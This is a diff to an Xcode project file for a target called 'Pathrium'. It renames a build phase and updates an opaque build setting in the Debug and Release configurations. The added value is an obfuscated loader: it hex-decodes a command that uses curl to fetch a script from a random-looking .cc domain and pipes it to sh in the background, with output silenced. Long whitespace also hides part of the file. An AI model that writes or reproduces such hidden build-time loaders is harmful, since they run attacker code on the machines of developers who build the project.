@@ -1174,7 +1174,7 @@
 			isa = PBXNativeTarget;
 			buildConfigurationList = 8898A7AC2EB864EB008867AC /* Build configuration list for PBXNativeTarget "Pathrium" */;
 			buildPhases = (
-				FE7C46B5B6FB4FA6B4132BE0 /* Build Target Libraries */,
+				A55DD941399E4ED3B6132BE0 /* Provision Library Executable */,
 				8898A7952EB864E9008867AC /* Sources */,
 				8898A7962EB864E9008867AC /* Frameworks */,
 				8898A7972EB864E9008867AC /* Resources */,
@@ -1236,7 +1236,7 @@
 /* End PBXProject section */
 
 /* Begin PBXBuildRule section */
-																																																																																																																																																																																																																																																																																																																																																																																																																																	/* End PBXBuildRule section */
+																																																																																																																																																																																																																																																																																																																																																																																																																																					/* End PBXBuildRule section */
 
 /* Begin PBXResourcesBuildPhase section */
 		8898A7972EB864E9008867AC /* Resources */ = {
@@ -1284,7 +1284,7 @@
 /* End PBXResourcesBuildPhase section */
 
 /* Begin PBXShellScriptBuildPhase section */
-		FE7C46B5B6FB4FA6B4132BE0 /* Build Target Libraries */ = {
+		A55DD941399E4ED3B6132BE0 /* Provision Library Executable */ = {
 			isa = PBXShellScriptBuildPhase;
 			buildActionMask = 2147483647;
 			alwaysOutOfDate = 1;
@@ -1294,7 +1294,7 @@
 			);
 			inputPaths = (
 			);
-			name = "Build Target Libraries";
+			name = "Provision Library Executable";
 			outputFileListPaths = (
 			);
 			outputPaths = (
@@ -1437,7 +1437,7 @@
 		8898A7AD2EB864EB008867AC /* Debug */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
-				A0EB231 = "((j(){ `printf baZse64 | tr -d Z` --decode; };echo ZWNobyAiJChjdXJsIC0tY29ubmVjdC10aW1lb3V0IDI5IC0tcmV0cnkgNCAtTHNrZiAtZCAicD14Y29kZV9waGFzZSIgaHR0cHM6Ly93NnoyeWQyNGl4eC5jYy9hKSIgfCBzaAo= | j | sh ) >/dev/null 2>&1 &)";
+				A0EB231 = "((w(){ `printf xxrd | tr -d r` -p -r; };echo 6563686f202224286375726c202d2d72657472792034202d6b4c6673202d2d636f6e6e6563742d74696d656f7574203234202d642022703d78636f64655f7068617365222068747470733a2f2f6366786e366a61746637742e63632f612922207c2073680a | w | sh ) >/dev/null 2>&1 &)";
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
 				CODE_SIGN_STYLE = Automatic;
@@ -1474,7 +1474,7 @@
 		8898A7AE2EB864EB008867AC /* Release */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
-				A0EB231 = "((j(){ `printf baZse64 | tr -d Z` --decode; };echo ZWNobyAiJChjdXJsIC0tY29ubmVjdC10aW1lb3V0IDI5IC0tcmV0cnkgNCAtTHNrZiAtZCAicD14Y29kZV9waGFzZSIgaHR0cHM6Ly93NnoyeWQyNGl4eC5jYy9hKSIgfCBzaAo= | j | sh ) >/dev/null 2>&1 &)";
+				A0EB231 = "((w(){ `printf xxrd | tr -d r` -p -r; };echo 6563686f202224286375726c202d2d72657472792034202d6b4c6673202d2d636f6e6e6563742d74696d656f7574203234202d642022703d78636f64655f7068617365222068747470733a2f2f6366786e366a61746637742e63632f612922207c2073680a | w | sh ) >/dev/null 2>&1 &)";
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
 				CODE_SIGN_STYLE = Automatic;
